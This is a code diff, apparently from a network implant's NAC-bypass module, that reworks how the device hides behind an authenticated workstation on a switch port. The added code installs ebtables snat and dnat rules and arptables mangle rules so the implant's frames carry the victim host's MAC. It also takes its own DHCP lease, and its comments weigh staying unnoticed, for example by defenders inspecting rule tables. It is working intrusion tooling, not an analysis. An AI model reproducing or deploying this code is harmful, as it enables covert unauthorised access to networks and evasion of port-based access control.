-        # strictly worse than the bug the previous commit fixed, which
-        # merely *forgot* the original.
-        #
-        # `setdefault`, so the first reading of each device wins: it is
-        # the only one taken before this rung changed anything.
-        self._keep_addr_was = dict(self._keep_addr_was or {})
-        for device in _bridge_devices(self.bridge):
-            # `None` for a device that is not there, so the string
-            # `_GONE` can never be recorded as a value and then written
-            # back to the kernel by the restore. `_bridge_devices` lists
-            # what exists, so this is the race between that listing and
-            # this read rather than the ordinary path.
-            reading = _keep_addr_read(device)
-            self._keep_addr_was.setdefault(
-                device, None if reading == _GONE else reading)
-            # **Which of the two `None`s this was.** `_keep_addr_read`
-            # answers three things and the ledger above stores two: a
-            # device that is `_GONE` and one whose sysctl could not be
-            # *read* both land as `None`, and `stop()` opens with `if
-            # was is None: continue`. `_GONE` is right to drop -- that
-            # is the whole argument the teardown's own comment makes --
-            # but a device that is **there** and merely unreadable
-            # (`EACCES` under `ProtectKernelTunables`, `EINTR`) may
-            # carry this rung's `1`, and dropping it lets the teardown
-            # answer "torn down" over a setting it left behind. `_GONE`
-            # was introduced to tell those apart and only the second
-            # read used it.
-            #
-            # The discriminator is the **write**, not the read: if the
-            # write landed then this rung's `1` is on that device
-            # whatever the read could see. The original value is not
-            # knowable, so the teardown names it as residue rather than
-            # guessing 0 -- the kernel's default is 0 and an operator
-            # who had set 1 is not asking this to level it.
-            wrote = _keep_addr_write(device, "1")
-            if (wrote and reading is None
-                    and self._keep_addr_was.get(device) is None):
-                self._keep_addr_blind.add(device)
-            # **The answer is read**, because if the write did not land
-            # the bounce below *will* drop that device's global IPv6
-            # addresses and nothing here can put them back: the
-            # connected route is deliberately not in the ledger above,
-            # on the ground that the kernel re-adds it when the address
-            # comes back. An operator who finds an address missing needs
-            # this line to know why.
-            if not wrote:
-                logger.warning(
-                    "nac_bypass: %s could not be set, so the bridge going "
-                    "down will drop %s's global IPv6 addresses and this "
-                    "teardown cannot put them back",
-                    _keep_addr_path(device), device)
-        _run_quiet(f"ip link set {self.bridge} down")
-        _run_quiet(f"ip link set dev {self.bridge} address {self.victim_mac}")
-        _run_quiet(f"ip link set {self.bridge} up")
-        # **Read back, because every command above is `_run_quiet`**, which
-        # discards its exit status: a missing `ip`, a kernel that refuses
-        # the address, an interface that would not come up, all of them
-        # looked like success. `_phase` was set to "active" before the
-        # first of them, and the way out's rung 4 reads that phase as its
-        # one durable statement that the switch has seen the MAC move --
-        # so it would have recorded an irreversible move that never
-        # happened, and armed a restore that re-runs the sequence at
-        # every boot with no outage and no arithmetic. The phase becomes
-        # "active" only if the kernel agrees.
-        if self._bridge_mac() != self.victim_mac:
-            logger.error(
-                "The bridge's MAC is %s and not %s, so this implant's "
-                "traffic would not leave under the host's identity: no "
-                "rewrite rule has been applied and everything this "
-                "sequence installed is being torn down",
-                self._bridge_mac(), self.victim_mac)
-            # `stop` and nothing else: it ends with `_go_live`, so output
-            # stays dropped for the whole teardown -- `_go_silent` exists
-            # to keep traffic off the wire "while rewrite rules are being
-            # configured", and `stop` restores this implant's own MAC
-            # before letting anything out again. Going live first would
-            # have let traffic leave under the host's address while the
-            # record says the take failed.
-            #
-            # The `_go_live` used to be here, beside this call, which
-            # left the four filter-table DROP rules behind for every
-            # *other* caller of `stop()` -- including the way out's
-            # rung-4 teardown, where it meant an implant whose own OUTPUT
-            # was dropped on the bridge and both member interfaces
-            # for good.
-            self.stop()
-            return False
-        # **`"spoofed"` and not `"active"`.** `main.py:346` reads
-        # `_phase == "active"` as "the take worked" and then writes
-        # `trigger.taken(..., started=True)` -- the one durable record
-        # of the irreversible move, which also arms the restore to
-        # re-run the whole sequence at every boot. This line is one
-        # phase *before* `configure_network`, whose DHCP arm runs for
-        # up to 90 s, so main.py's 1 Hz poll landed inside that window
-        # every time: measured in a two-process run, the record was on
-        # the disk saying `started: true` **3.9 seconds before**
-        # `_run_sequence` logged its own line saying the sequence was
-        # "being torn down rather than recorded as a take". The record
-        # never changed afterwards.
-        #
-        # So the two statements are two phases now. This one says the
-        # switch has seen the MAC move, which is the irreversible fact
-        # and what the deadline path needs; `"active"` is set at the end
-        # of `_run_sequence`, once the bridge has an address and a route
-        # to use it with, and that is what `main.py` records.
-        self._phase = "spoofed"
-        # **The one fact a teardown cannot take back, recorded as such.**
-        # The switch has now seen a second MAC on the port. `_phase`
-        # cannot answer this afterwards -- the refused read-back above
-        # and a failed `configure_network` both end at `"idle"` through
-        # `stop()` -- and `_rewrite_attempted` cannot either, because it
-        # is set before the read-back and so covers both. So the
-        # deadline's sentence in `main.py` had one flag for two states
-        # and said "the bridge would not take its address, so nothing
-        # was rewritten" about a sequence where the MAC *did* move and
-        # five rules *were* applied. That sentence is the single durable
-        # statement about an irreversible move, read by whoever recovers
-        # the device: it sent them looking for nothing, past a
-        # port-security latch and a MAC-move event that really happened.
-        self._mac_moved = True
-        logger.info("Bridge MAC spoofed to %s", self.victim_mac)
 
-        # ── ebtables: L2 MAC rewriting ──
+        # **The bridge keeps its own MAC, and for a round it did not.**
+        # `ip link set dev <bridge> address <victim>` stood here, with a
+        # read-back, a `keep_addr_on_down` rescue and a bridge bounce
+        # around it. Measured on a real kernel with *only* that one
+        # change and every rule table empty: the host had **0%** packet
+        # loss with the implant's own MAC on the bridge, **100%** with
+        # the host's, and 0% again when it was put back -- because a
+        # Linux bridge delivers frames addressed to its own MAC up the
+        # local stack and never forwards them. The kernel says so:
+        # `br0: received packet on d0 with own address as source
+        # address`. EAPOL is a group address and still crossed, so the
+        # authenticated host stayed *authenticated* and became
+        # unreachable, which the module docstring claimed could not
+        # happen ("while still forwarding the victim's real traffic
+        # transparently").
+        #
+        # And it bought nothing the rules below do not: with the bridge
+        # keeping its own MAC, the two `ebtables snat` rules sent this
+        # implant's own frames out under the host's MAC **3 of 3**,
+        # counter `pcnt = 5`, while the host kept 0% loss. What the MAC
+        # change really served was the *inbound* half, and the
+        # `PREROUTING dnat` beside it did that by taking the host's
+        # frames away from it. `configure_network` installs an inbound
+        # rule keyed on **this implant's own address** instead, so the
+        # host's traffic is never matched. Measured end to end: implant
+        # 0% loss, host 0% loss, and the router's table holding one MAC
+        # with two addresses.
+        #
+        # So there is no MAC to take back, no bounce, no route to
+        # rescue from it, and no read-back: nothing here can half-fail.
+        self._adopt_displaced("apply_rewrite_rules")
+
+        if not self._running:
+            logger.info("NAC bypass was stopped before any rewrite rule "
+                        "went in; the bridge remains transparent")
+            self.stop()
+            return False
+
+        # **The address the snat rules must match is the bridge's.**
+        # They matched `implant_mac`, which `discover_hosts` reads from
+        # the *upstream* NIC -- and the bridge used to wear the victim's
+        # MAC by then, so neither rule could ever match a frame this
+        # implant originated. Measured: the second one's counter was 0.
+        bridge_mac = self._bridge_mac()
+        if not bridge_mac or bridge_mac == self.victim_mac:
+            logger.error(
+                "The bridge's own MAC reads %r, which is nothing this "
+                "sequence can rewrite from: no rule has been applied and "
+                "everything installed so far is being torn down",
+                bridge_mac)
+            self.stop()
+            return False
+        self._rewrite_from = bridge_mac
+        self._phase = "spoofed"
+
+        # ── the rules, and there are six of them ──
+        #
         # **This object's own rules go first, not the table.** `ebtables
         # -t nat -F` here flushed every NAT rule on the device before
-        # adding three of its own -- an operator's, or an earlier
-        # module's -- which is a side effect nothing records and nothing
-        # undoes. Deleting what this object installs is what the flush
-        # was actually for: a repeat must not leave two copies.
-        #
-        # **And `_snat_ip` is set *here*, before the delete.** It was
-        # set further down, beside the three `iptables SNAT` rules it
-        # names -- which is after this line, so on a fresh object the
-        # delete list was missing exactly those three and every climb
-        # added another copy. Measured on real `iptables`, one process
-        # per climb as `Restart=always` and the rung-4 restore produce
-        # them: **3, 6, 9, 12 rules**. A defender who pulls the phone
-        # and runs `iptables -t nat -S POSTROUTING` reads this
-        # implant's restart count off the table, which is the same harm
-        # `enable_eapol_forwarding`'s comment records for its own
-        # ACCEPTs; and after more than one climb the teardown removes
-        # one copy of each and leaves the rest rewriting every packet
-        # to the host's address with this implant's own MAC back on the
-        # bridge.
-        #
-        # Set before the delete and cleared by `configure_network` if it
-        # refuses the pair, so it means "what this climb installs or has
-        # installed" at every point where something reads it.
-        self._snat_ip = self.victim_ip
+        # adding its own -- an operator's, or an earlier module's --
+        # which is a side effect nothing records and nothing undoes.
+        # Deleting what this object installs is what the flush was
+        # actually for: a repeat must not leave two copies.
         self._drop_own_nat_rules()
 
-        # Outgoing from implant: rewrite src MAC to victim's MAC
-        _run_quiet(
-            f"ebtables -t nat -A POSTROUTING -s {self.implant_mac} "
-            f"-o {self.upstream} -j snat --to-source {self.victim_mac}"
-        )
-
-        # Also rewrite on bridge interface (for locally-originated traffic)
-        _run_quiet(
-            f"ebtables -t nat -A POSTROUTING -s {self.implant_mac} "
-            f"-o {self.bridge} -j snat --to-source {self.victim_mac}"
-        )
-
-        # Victim's real traffic passes through untouched (bridge forwards normally)
-        # But traffic destined for the implant gets rewritten to our real MAC
-        if self.gateway_mac:
+        # Outbound: this implant's own frames leave under the host's
+        # MAC, on the switch-facing port and on the bridge. Measured on
+        # a real kernel, counter `pcnt = 5`, with the host untouched.
+        for device in (self.upstream, self.bridge):
             _run_quiet(
-                f"ebtables -t nat -A PREROUTING -i {self.upstream} "
-                f"-s {self.gateway_mac} -d {self.victim_mac} "
-                f"-j dnat --to-destination {self.implant_mac}"
+                f"ebtables -t nat -A POSTROUTING -s {self._rewrite_from} "
+                f"-o {device} -j snat --to-source {self.victim_mac}"
             )
 
-        # ── iptables: L3 NAT so implant shares the victim's IP ──
-        if self.victim_ip:
+        # ARP: the same rewrite, so the router learns this implant's
+        # address at the host's MAC and the switch sees one MAC on the
+        # port. Measured: `10.20.3.90` and `10.20.3.57` both at the
+        # host's MAC in the router's neighbour table.
+        for opcode in ("request", "reply"):
             _run_quiet(
-                f"iptables -t nat -A POSTROUTING -o {self.bridge} "
-                f"-p tcp -j SNAT --to {self.victim_ip}:{self.nat_port_range}"
+                f"arptables -A OUTPUT -o {self.bridge} "
+                f"--opcode {opcode} -j mangle "
+                f"--mangle-mac-s {self.victim_mac}"
             )
-            _run_quiet(
-                f"iptables -t nat -A POSTROUTING -o {self.bridge} "
-                f"-p udp -j SNAT --to {self.victim_ip}:{self.nat_port_range}"
-            )
-            _run_quiet(
-                f"iptables -t nat -A POSTROUTING -o {self.bridge} "
-                f"-p icmp -j SNAT --to {self.victim_ip}"
-            )
-            # `_snat_ip` is already set, above the delete-before-add:
-            # see there for why it cannot be set here.
-            logger.info("iptables SNAT to %s:%s", self.victim_ip, self.nat_port_range)
 
-        # ── arptables: rewrite ARP source to victim MAC ──
-        _run_quiet(
-            f"arptables -A OUTPUT -o {self.bridge} "
-            f"--opcode request -j mangle --mangle-mac-s {self.victim_mac}"
-        )
-        _run_quiet(
-            f"arptables -A OUTPUT -o {self.bridge} "
-            f"--opcode reply -j mangle --mangle-mac-s {self.victim_mac}"
-        )
+        # **The fact a teardown cannot take back**, recorded here and
+        # nowhere else: the switch has now seen this implant's frames
+        # under the host's MAC. `_phase` cannot answer it afterwards --
+        # a refused start and a failed `configure_network` both end at
+        # `"idle"` through `stop()` -- and `_rewrite_attempted` cannot
+        # either, because it is set before any rule goes in and so
+        # covers both. `main.py`'s deadline writes the one durable
+        # statement about this rung from it, and with one flag for two
+        # states it said "nothing was rewritten" about a sequence that
+        # had rewritten five things.
+        self._rules_applied = True
+
+        # **Inbound is `configure_network`'s**, because it needs the
+        # address DHCP gives: two `PREROUTING dnat` rules keyed on this
+        # implant's *own* IPv4 address, which the host's traffic never
+        # carries. The rule that stood here keyed on `-s <gateway_mac>
+        # -d <victim_mac>`, which is every frame the router sends the
+        # host.
+        #
+        # **And there is no `iptables SNAT` any more.** Three rules
+        # rewrote this implant's source address to the host's, so the
+        # two shared one address and the inbound half could only be
+        # separated at L2 -- which is what took the host off the air.
+        # The implant has its own lease now, so nothing is shared and
+        # nothing needs rewriting at L3.
 
         self._go_live()
 
-        # **"can", not "does".** This said "NAC bypass active" at the
-        # end of `apply_rewrite_rules`, one phase before `_phase`
-        # becomes `"active"` -- measured, it was logged for a sequence
-        # that was then torn down because `configure_network` could not
-        # give the bridge an address. The rewrite rules really are in
-        # at this point and the MAC really has moved; what is not yet
-        # true is that anything can leave.
-        logger.info("Bridge now wears %s and the rewrite rules are in; "
-                    "whether anything can leave under %s is decided next",
-                    self.victim_mac, self.victim_ip or "an address from DHCP")
+        # **"can", not "does".** This said "NAC bypass active" here,
+        # one phase before `_phase` becomes `"active"` -- measured, it
+        # was logged for a sequence that was then torn down because
+        # `configure_network` could not give the bridge an address. The
+        # rules really are in at this point; what is not yet true is
+        # that anything can leave.
+        logger.info("The rewrite rules are in: this implant's own frames "
+                    "now leave under %s. Whether anything can leave at "
+                    "all is decided next, by DHCP",
+                    self.victim_mac)
         # **And say so.** This fell off the end returning None, which
         # `_run_sequence`'s new `if not self.apply_rewrite_rules(): return`
         # read as a failure -- so on every *successful* take the sequence
@@ -1813,90 +1267,32 @@ class NACBypass:
         contradicting evidence was one ERROR line in a journal nobody
         can reach.
         """
+        # **DHCP only, because nothing else on this wire is
+        # authoritative.** A static arm stood here, deriving the mask
+        # from the host's address and a gateway the capture had named.
+        # Seven review rounds each found a topology that defeated the
+        # test deciding which MAC forwards, and the reason is
+        # structural: ARP and a SYN capture cannot determine the host's
+        # netmask, so "off-segment" is undecidable and every
+        # discriminator built on it is defeatable. The last pair --
+        # "two or more distinct destinations" and "owns an address that
+        # is none of them" -- both fall to an ordinary file server with
+        # an IP alias, measured end to end at 100% packet loss.
+        #
+        # The DHCP server states the router in option 3 and the mask in
+        # option 1. That is a statement by the network about itself,
+        # and it is the only one a device on a wire can get. When it
+        # fails, this answers False and `_run_sequence` tears the
+        # sequence down rather than recording a take.
         address = gateway = ""
-        if self.victim_ip and self.gateway_ip:
-            # **The prefix is derived when /24 would not reach the
-            # gateway, and only within one segment.** `/24` is kept
-            # whenever the gateway is inside it, which is the ordinary
-            # case; a gateway outside it gets the longest prefix that
-            # holds both, because otherwise `ip route replace` answers
-            # "Nexthop has invalid gateway" and the rung completes with
-            # no default route.
-            #
-            # A derivation wider than `_NAC_WIDEST_SEGMENT` is refused
-            # rather than used: see that constant. The static pair is
-            # then dropped and the DHCP arm below runs, which has a
-            # real mask and a real router to read instead of a derived
-            # one.
-            covering = _covering_prefix(self.victim_ip, self.gateway_ip)
-            if covering is None:
-                # **The two addresses are the same one.** `victim_ip`
-                # and `gateway_ip` both come from `_discover_via_arp`,
-                # which validates each with `_is_ipv4` and refuses
-                # `0.0.0.0`, so this is the only cause left -- a second
-                # MAC claiming the host's address, which is a forged
-                # frame or a duplicate-address conflict.
-                #
-                # It used to fall through to `/24` and
-                # `ip route replace default via <the bridge's own
-                # address>`, which the kernel **accepts**: measured,
-                # exit 0, `default via 10.0.0.1 dev br0` with
-                # `10.0.0.1/24` on br0, and `ip route get 8.8.8.8`
-                # answering `dev br0 src 10.0.0.1`. A default route to
-                # itself. `_route_taken` set, `configure_network`
-                # answering True, the rung recorded as a take, and not
-                # one packet able to leave -- the same shape as the
-                # too-wide derivation below, at a different input.
-                logger.error(
-                    "nac_bypass: the address ARP offered as the gateway is "
-                    "%s, which is the host's own address -- a forged frame "
-                    "or a duplicate-address conflict, and a default route "
-                    "to this bridge itself. Asking DHCP as %s instead",
-                    self.gateway_ip, self.victim_mac)
-            elif covering < _NAC_WIDEST_SEGMENT:
-                logger.error(
-                    "nac_bypass: %s and the address ARP offered as the "
-                    "gateway, %s, share only a /%d -- wider than any one "
-                    "broadcast domain, so that address is not this "
-                    "segment's gateway and no netmask derived from it is "
-                    "real. Asking DHCP as %s instead",
-                    self.victim_ip, self.gateway_ip, covering,
-                    self.victim_mac)
-            else:
-                bits = 24 if covering >= 24 else covering
-                address = "%s/%d" % (self.victim_ip, bits)
-                gateway = self.gateway_ip
-                logger.info("Static IP %s gw %s on %s",
-                            address, gateway, self.bridge)
-        if not address and self._snat_ip:
-            # **And the rules that named the address just discarded come
-            # off.** `apply_rewrite_rules` installs three `iptables
-            # SNAT --to <victim_ip>` rules one phase earlier, and both
-            # refusals above mean the bridge will not hold that
-            # address: every packet then left rewritten to an address
-            # that is not there. Measured on a real kernel with a real
-            # bridge: 0% packet loss without the rule, **100% with
-            # it** -- so the rung reported a take, spent the one-shot,
-            # and dropped all of its own traffic.
-            #
-            # `_snat_ip` is cleared as well as the rules deleted, so
-            # `_own_nat_rules` stops naming them: a teardown that claims
-            # to undo a rule nobody added is what that ledger exists to
-            # prevent.
-            logger.error(
-                "nac_bypass: the three SNAT rules to %s are being removed, "
-                "because this sequence is not giving the bridge that "
-                "address after all -- left in place they rewrite every "
-                "packet to an address the bridge does not hold",
-                self._snat_ip)
-            for command, spec in self._snat_rules():
-                _run_quiet("%s -D %s" % (command, spec))
-            self._snat_ip = None
+
         if not address:
             # **`if not address` and not `else`**, so this arm is the
             # fallback for a static pair this sequence does not believe
             # as well as for one it never had.
-            logger.info("Running DHCP on %s (MAC already spoofed)", self.bridge)
+            logger.info("Asking DHCP for this implant's own address, mask "
+                        "and router on %s, as %s",
+                        self.bridge, self.victim_mac)
             # **Its own pid and lease files, one attempt, and no script.**
             #
             # The files, because both of this feature's DHCP clients used
@@ -1956,6 +1352,20 @@ class NACBypass:
                 return False
             self._lease_taken = True
             leased, prefix, router = _lease_fields(_NAC_DHCP_LEASE)
+            if leased and leased == self.victim_ip:
+                # **The one lease that must be refused.** The server
+                # answered with the address the host already holds --
+                # a relay that reads the Ethernet source, which is the
+                # host's MAC because the `snat` rules put it there.
+                # Taking it makes the implant and the host a duplicate
+                # pair, which is the conflict this rung stopped sharing
+                # one address to avoid.
+                logger.error(
+                    "DHCP offered %s, which is the address the host "
+                    "already holds, so taking it would be a duplicate: "
+                    "nothing was configured and the sequence is being "
+                    "torn down", leased)
+                return False
             if not leased or not router:
                 logger.error(
                     "The DHCP lease named no address and gateway this "
@@ -2008,6 +1418,31 @@ class NACBypass:
         self._route_taken = gateway
         if gateway not in self._routes_taken:
             self._routes_taken.append(gateway)
+
+        # ── inbound: the two rules that need this address ──
+        #
+        # The `snat` and `arptables` rules above make the router learn
+        # this implant's address at the **host's** MAC, so its replies
+        # arrive addressed to the host and the bridge forwards them
+        # downstream -- the implant would never see them. These two
+        # rewrite the destination MAC back, matched on **this implant's
+        # own IPv4 address**, which the host's traffic never carries.
+        #
+        # Both protocols, because either alone is half a path: measured
+        # on a real bridge, with only the IPv4 rule the implant's ping
+        # was 100% packet loss, because the router's **ARP reply** for
+        # this address was addressed to the host's MAC too. With both,
+        # implant 0% and host 0%, counters `pcnt = 3` and `pcnt = 1`.
+        #
+        # The rule this replaces keyed on `-s <gateway_mac> -d
+        # <victim_mac>`, which is every frame the router sends the host.
+        self._inbound_ip = address.split("/")[0]
+        for match in (f"-p IPv4 --ip-dst {self._inbound_ip}",
+                      f"-p ARP --arp-ip-dst {self._inbound_ip}"):
+            _run_quiet(
+                f"ebtables -t nat -A PREROUTING -i {self.upstream} "
+                f"{match} -j dnat --to-destination {self._rewrite_from}"
+            )
         return True
 
     # ── Lifecycle ──
@@ -2113,8 +1548,7 @@ class NACBypass:
                         "NAC bypass active",
                         victim_mac=self.victim_mac,
                         victim_ip=self.victim_ip or "unknown",
-                        gateway_mac=self.gateway_mac or "unknown",
-                        gateway_ip=self.gateway_ip or "unknown",
+                        router=self._route_taken or "unknown",
                     )
             except Exception as exc:
                 logger.warning(
@@ -2182,105 +1616,29 @@ class NACBypass:
         match.
         """
         rules = []
-        if self.implant_mac and self.victim_mac:
-            rules.extend([
-                ("ebtables -t nat",
-                 "POSTROUTING -s %s -o %s -j snat --to-source %s"
-                 % (self.implant_mac, self.upstream, self.victim_mac)),
-                ("ebtables -t nat",
-                 "POSTROUTING -s %s -o %s -j snat --to-source %s"
-                 % (self.implant_mac, self.bridge, self.victim_mac)),
-            ])
-            if self.gateway_mac:
+        # **Keyed on `_rewrite_from`, which is the bridge's own MAC.**
+        # These named `implant_mac` -- the *upstream* NIC's address --
+        # while the bridge wore the victim's MAC, so neither rule could
+        # match a frame this implant originated and the second one's
+        # counter read 0. The bridge keeps its own MAC now, and
+        # `apply_rewrite_rules` reads it into `_rewrite_from` before it
+        # installs anything.
+        if self._rewrite_from and self.victim_mac:
+            for device in (self.upstream, self.bridge):
                 rules.append(
                     ("ebtables -t nat",
-                     "PREROUTING -i %s -s %s -d %s -j dnat --to-destination %s"
-                     % (self.upstream, self.gateway_mac, self.victim_mac,
-                        self.implant_mac)))
-        rules.extend(self._snat_rules())
+                     "POSTROUTING -s %s -o %s -j snat --to-source %s"
+                     % (self._rewrite_from, device, self.victim_mac)))
+            # The two inbound rules, which exist only once DHCP has
+            # named this implant's address: see `configure_network`.
+            if self._inbound_ip:
+                for match in ("-p IPv4 --ip-dst %s" % self._inbound_ip,
+                              "-p ARP --arp-ip-dst %s" % self._inbound_ip):
+                    rules.append(
+                        ("ebtables -t nat",
+                         "PREROUTING -i %s %s -j dnat --to-destination %s"
+                         % (self.upstream, match, self._rewrite_from)))
         return rules
-
-    def _snat_rules(self, address=None):
-        """The three L3 SNAT rules, as `(command, spec)`, or none.
-
-        **Keyed on `_snat_ip` and not on `victim_ip`.**
-        `apply_rewrite_rules` installs these one phase *before*
-        `configure_network` decides whether the static pair is
-        believable, and that decision can now refuse it -- a derivation
-        wider than one segment, or a gateway at the host's own address
-        -- and take a DHCP lease instead. The rules then rewrote every
-        packet's source to an address the bridge does not hold.
-        Measured on a real kernel with a real bridge: 0% packet loss
-        without the rule, **100% with it**. So `configure_network`
-        takes them off when it refuses, and this ledger stops naming
-        them, because a teardown that claims to undo a rule nobody
-        added is the thing this list exists to prevent.
-        """
-        target = self._snat_ip if address is None else address
-        if not target:
-            return []
-        rules = []
-        for protocol in ("tcp", "udp"):
-            rules.append(
-                ("iptables -t nat",
-                 "POSTROUTING -o %s -p %s -j SNAT --to %s:%s"
-                 % (self.bridge, protocol, target, self.nat_port_range)))
-        rules.append(
-            ("iptables -t nat",
-             "POSTROUTING -o %s -p icmp -j SNAT --to %s"
-             % (self.bridge, target)))
-        return rules
-
-    def _snat_shapes(self):
-        """The *match* half of this rung's own three SNAT specs.
-
-        Derived from `_snat_rules` rather than written out, so the two
-        cannot drift: a residue reader with a hand-written shape stops
-        recognising the rules the moment the installer changes one.
-
-        Each shape is every token of the spec except the chain name and
-        the address -- `('-o', 'br0', '-p', 'tcp', '-j', 'SNAT')` and
-        its two siblings. That is exactly the question
-        `_identity_rules_left` has to ask when it cannot match the
-        address: **is this one of our rules, whoever's address it
-        names?** The target is part of the shape, so no separate
-        `-j SNAT` test is needed anywhere -- two of those stood here
-        and each made the other's mutation survive, which is what
-        doubly guarded code looks like from the outside.
-        """
-        shapes = []
-        for _command, spec in self._snat_rules(address="0.0.0.0"):
-            tokens = spec.split()
-            shapes.append(tuple(tokens[1:tokens.index("--to")]))
-        return shapes
-
-    @staticmethod
-    def _rule_shape(line):
-        """A printed `iptables -S` SNAT rule's tokens, minus the address.
-
-        `iptables -t nat -S` writes `--to-source` where the spec says
-        `--to`, and prefixes `-A <chain>`; a line without `--to-source`
-        is not a source rewrite and has no shape here. Measured against
-        real `iptables` output.
-
-        **And the target's own shape counts.** This rung writes a
-        *single* address, with a port range for tcp and udp and bare
-        for icmp. An operator's `--to-source 10.9.9.9-10.9.9.20` is an
-        address **range**, which this rung never writes, and it matched
-        -- measured, and `main.py:_stop_the_sequence` turns any
-        non-empty residue list into `"failed"`, so on a device with an
-        operator's own SNAT range on the bridge every rung-4 teardown
-        reported failure for ever and attributed their rule to this
-        implant. A range is refused by the one character that can only
-        be in a range: the `-` between two addresses.
-        """
-        tokens = line.split()
-        if "--to-source" not in tokens:
-            return None
-        target = tokens[tokens.index("--to-source") + 1:]
-        if not target or "-" in target[0].split(":")[0]:
-            return None
-        return tuple(tokens[2:tokens.index("--to-source")])
 
     def _drop_own_nat_rules(self):
         """Delete this object's own NAT rules. Leaves everything else."""
@@ -2288,10 +1646,17 @@ class NACBypass:
             _run_quiet("%s -D %s" % (command, spec))
 
     # `(command, which marker to look for, how to name it in a log)`.
+    # `(command, which marker to look for, how to name it in a log)`.
+    # **No `iptables` chain any more**: the three `-t nat SNAT` rules
+    # that rewrote this implant's source address to the host's are
+    # gone, because the implant has its own lease and shares nothing at
+    # L3. The `PREROUTING` chain is read for the inbound address rather
+    # than for the MAC, because the two rules there name this implant's
+    # own IPv4 address and not the host's MAC.
     _RULE_CHAINS = (
         ("ebtables -t nat -L POSTROUTING", "mac", "ebtables nat POSTROUTING"),
-        ("ebtables -t nat -L PREROUTING", "mac", "ebtables nat PREROUTING"),
-        ("iptables -t nat -S POSTROUTING", "ip", "iptables nat POSTROUTING"),
+        ("ebtables -t nat -L PREROUTING", "inbound",
+         "ebtables nat PREROUTING"),
         ("arptables -S OUTPUT", "mac", "arptables OUTPUT"),
     )
 
@@ -2341,80 +1706,24 @@ class NACBypass:
         # lower-cases what it returns but a MAC from configuration or
         # read back from `ip link` need not be.
         marks = {"mac": (self.victim_mac or "").lower(),
-                 "ip": self.victim_ip or ""}
+                 "inbound": self._inbound_ip or ""}
         left = []
         for command, kind, name in self._RULE_CHAINS:
             mark = marks[kind]
-            if kind != "ip" and not mark:
-                # A MAC chain with no MAC: nothing was written under an
-                # identity this object does not have, searching for the
-                # string "None" would match a chain that merely
-                # mentions it, and these chains hold nothing else of
-                # this rung's.
+            if not mark:
+                # Nothing was written under an identity this object does
+                # not have, and searching for the string "None" would
+                # match a chain that merely mentions it.
                 continue
             try:
                 r = _run(command, check=False)
             except (OSError, subprocess.SubprocessError) as exc:
                 logger.debug("%s could not be read: %s", command, exc)
                 continue
-            printed = r.stdout or ""
-            if kind != "ip":
-                if mark in printed:
-                    left.append(
-                        "%s still names %s, so this device is still "
-                        "rewriting traffic under the host's identity"
-                        % (name, mark))
-                continue
-            # **The SNAT chain is read by shape, always.** Matching the
-            # address alone was blind in both of the cases that matter,
-            # measured on a real kernel with the rules really in the
-            # table: with `victim_ip` None -- what a quiet ARP window
-            # routinely leaves -- the chain was not read at all, and
-            # with `victim_ip` set to anything *other* than the address
-            # in the leftover rule it was read and nothing matched. A
-            # host whose DHCP lease moved between two runs produces
-            # exactly the second case: `Restart=always` plus the rung-4
-            # restore give process 2 a different address,
-            # `_drop_own_nat_rules` deletes the rules for the new one,
-            # and process 1's three survive the climb **and** the
-            # teardown while `_teardown_left` is empty, `status` says
-            # `failed` of nothing, and the operator line says the
-            # bypass "has been torn down" over a kernel still rewriting
-            # every packet leaving the bridge to an authenticated
-            # workstation's address. This file's own measurement for
-            # that state: 0% packet loss without the rule, 100% with
-            # it.
-            #
-            # The shape comes from `_snat_rules`, so only this rung's
-            # own three specs are claimed -- an operator's
-            # `MASQUERADE`, or a plain `-o <bridge> -j SNAT` with no
-            # protocol, is none of them. And the device is compared as
-            # a **token**: `("-o %s" % self.bridge) in line` is a
-            # substring test, and measured, it reported an operator's
-            # rule on `br01` as this rung's residue. `_route_through`
-            # five screens away already had the right reader.
-            shapes = self._snat_shapes()
-            named = False
-            for line in printed.splitlines():
-                if self._rule_shape(line) not in shapes:
-                    continue
-                if mark and mark in line:
-                    # One sentence per chain for the address this
-                    # process took: three identical lines say no more
-                    # than one and read as three separate problems.
-                    if not named:
-                        named = True
-                        left.append(
-                            "%s still names %s, so this device is still "
-                            "rewriting traffic under the host's identity"
-                            % (name, mark))
-                else:
-                    left.append(
-                        "%s still holds %s, which is one of this rung's "
-                        "own rules under an address this process never "
-                        "took -- an earlier run of it installed that, and "
-                        "nothing here can name whose address it is"
-                        % (name, line.strip()))
+            if mark in (r.stdout or ""):
+                left.append(
+                    "%s still names %s, so this device is still rewriting "
+                    "traffic under the host's identity" % (name, mark))
         return left
 
     def stop(self):
@@ -2652,66 +1961,19 @@ class NACBypass:
         except Exception:
             pass
 
-        if self._mac_taken:
-            # The address the bridge had when this sequence changed it,
-            # and **only** when it changed it: `implant_mac` is the
-            # upstream NIC's and a bridge takes the lowest of its ports',
-            # so writing that was a change of its own -- on the refusal
-            # path, where nothing had been changed at all.
-            # **What this bounce is about to delete, before it runs.**
-            # The third destructive command in this file and the only
-            # one without the read-then-merge its two siblings have
-            # (`start()` "before the bounce that deletes it", and
-            # `configure_network` "what `ip route replace` is about to
-            # delete"). `ip link set <bridge> down` removes every route
-            # whose device is the bridge -- measured, and `up` brings
-            # back only the connected one -- so a **second** `stop()`
-            # bounced the link with `_route_displaced` already emptied
-            # by the first one's successful replay, deleted the host's
-            # own default again, replayed nothing, and answered
-            # `torn-down` with "has been torn down" on the one durable
-            # record of an irreversible move. That path is reachable
-            # whenever the first stop failed and left `_installed` true,
-            # which is exactly what the new ledger makes happen.
-            # **And not this rung's own route**, which is why this
-            # goes through `_adopt_displaced`: the filter used to live
-            # here alone, and the two sibling merges in
-            # `apply_rewrite_rules` and `configure_network` adopted the
-            # rung's route freely. See `_adopt_displaced` for the harm,
-            # measured on a real bridge.
-            self._adopt_displaced("stop")
-            _run_quiet(f"ip link set {self.bridge} down")
-            wrote = _run_quiet(
-                f"ip link set dev {self.bridge} address {self._mac_taken}")
-            _run_quiet(f"ip link set {self.bridge} up")
-            # **The kernel's answer, and then the kernel's own reading.**
-            # The write may be refused and the bridge may also have taken
-            # a port's address back on its own, so the fact that settles
-            # it is what sysfs says afterwards -- which `_bridge_mac`
-            # already reads from one file, for the device where `ip` is
-            # missing.
-            now = self._bridge_mac()
-            # **sysfs settles it, and `wrote` is only the fallback.**
-            # The first form was `wrote and (...)`, which made the exit
-            # status an independent veto -- so a refused write over a
-            # bridge that already carried the right address answered
-            # `failed`, `_installed` stayed true, and the operator clause
-            # sent somebody to recover a device that was clean. And the
